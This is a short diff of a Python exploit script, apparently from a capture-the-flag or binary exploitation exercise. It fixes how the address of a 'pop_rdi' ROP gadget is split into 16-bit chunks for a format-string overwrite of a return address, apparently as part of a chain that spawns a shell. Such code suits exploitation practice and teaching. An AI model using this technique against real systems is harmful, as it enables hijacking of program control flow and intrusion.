@@ -1047,7 +1047,7 @@ package1 = {
     (pop_rdi >> 0) & 0xffff:rip,
     (pop_rdi >> 16) & 0xffff:rip + 2,
     (pop_rdi >> 32) & 0xffff:rip + 4,
-    (binsh >> 48) & 0xffff:rip + 6,
+    (pop_rdi >> 48) & 0xffff:rip + 6,
 
 }
 order1 = sorted(package1, key=package1.get)
